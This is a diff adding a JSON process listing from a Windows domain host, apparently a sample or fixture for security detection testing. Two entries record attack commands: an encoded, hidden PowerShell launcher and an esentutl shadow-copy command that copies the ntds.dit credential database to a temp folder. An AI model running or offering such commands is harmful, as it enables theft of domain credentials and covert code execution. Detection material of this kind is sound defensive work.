@@ -1,0 +1,65 @@
+[
+ {
+  "pid": "4",
+  "name": "System",
+  "path": "",
+  "cmdline": "",
+  "uid": "-1",
+  "gid": "-1",
+  "start_time": "1588205100"
+ },
+ {
+  "pid": "612",
+  "name": "lsass.exe",
+  "path": "C:\\Windows\\System32\\lsass.exe",
+  "cmdline": "C:\\Windows\\system32\\lsass.exe",
+  "uid": "S-1-5-18",
+  "gid": "S-1-5-18",
+  "start_time": "1588343120"
+ },
+ {
+  "pid": "1648",
+  "name": "powershell.exe",
+  "path": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "cmdline": "\"C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -noP -sta -w 1 -enc SQBGACgAJABQAFMAVgBlAFIAUwBpAE8ATgBUAGEAYgBsAGUALgBQAFMAVgBlAHIAcwBpAE8ATgAuAE0AYQBKAE8AcgAgAC0AZwBFACAAMwApAHsAJAA5ADMA",
+  "uid": "THESHIRE\\pgustavo",
+  "gid": "THESHIRE\\Domain Users",
+  "start_time": "1588343180"
+ },
+ {
+  "pid": "6504",
+  "name": "whoami.exe",
+  "path": "C:\\Windows\\System32\\whoami.exe",
+  "cmdline": "\"C:\\windows\\system32\\whoami.exe\" /user",
+  "uid": "THESHIRE\\pgustavo",
+  "gid": "THESHIRE\\Domain Users",
+  "start_time": "1588343310"
+ },
+ {
+  "pid": "4164",
+  "name": "svchost.exe",
+  "path": "C:\\Windows\\System32\\svchost.exe",
+  "cmdline": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s WSearch",
+  "uid": "S-1-5-18",
+  "gid": "S-1-5-18",
+  "start_time": "1588343200"
+ },
+ {
+  "pid": "884",
+  "name": "explorer.exe",
+  "path": "C:\\Windows\\explorer.exe",
+  "cmdline": "C:\\Windows\\Explorer.EXE",
+  "uid": "THESHIRE\\pgustavo",
+  "gid": "THESHIRE\\Domain Users",
+  "start_time": "1588343250"
+ },
+ {
+  "pid": "3012",
+  "name": "cmd.exe",
+  "path": "C:\\Windows\\System32\\cmd.exe",
+  "cmdline": "cmd.exe /c esentutl /y /vss C:\\Windows\\NTDS\\ntds.dit /d C:\\Windows\\Temp\\ntds.dit",
+  "uid": "THESHIRE\\pgustavo",
+  "gid": "THESHIRE\\Domain Users",
+  "start_time": "1588343300"
+ }
+]
